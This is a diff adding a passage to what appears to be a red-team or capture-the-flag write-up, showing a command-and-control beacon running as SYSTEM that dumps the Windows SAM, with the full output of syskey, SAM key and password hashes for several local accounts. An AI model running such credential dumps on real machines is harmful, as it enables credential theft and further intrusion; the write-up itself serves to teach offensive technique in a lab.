@@ -454,6 +454,34 @@ And just as i thought this kills my IIS user beacon, this is because execute ass
 
 But my SYSTEM beacon remains alive
 
+```python
++-------------------------------------------------------------------------------------+
+
+[27/12 20:01:17] ethan [9a3fd615] beacon > lsadump_sam
+[27/12 20:01:17] [*] BOF: lsadump::sam
+[27/12 20:01:19] [*] Agent called server, sent [7.19 Kb]
+[27/12 20:01:19] [+] BOF output
+
+=== lsadump::sam ===
+Syskey: e7083307e93d372584854070f734ae21
+[*] SAM key AES: DataLen=32
+SAMKey: a565bc17ea0967702ebd6e0b7e35f04e
+
+Administrator:500:4366ec0f86e29be2a4a5e87a1ba922ec
+Guest:501:<empty>
+DefaultAccount:503:<empty>
+WDAGUtilityAccount:504:d7da45674bae3a0476c0f64b67121f7d
+alfonso:1000:f3c1fe6280bd6f3bd8bbe39491b97439
+roger:1001:ac54562d17d839edab4495ae6d2e11eb
+
+[+] 6 user(s)
+[27/12 20:01:19] [+] BOF finished
+
++--- Task [9a3fd615] closed ----------------------------------------------------------+
+```
+
+And now i can just dump the SAM
+
 
 
 
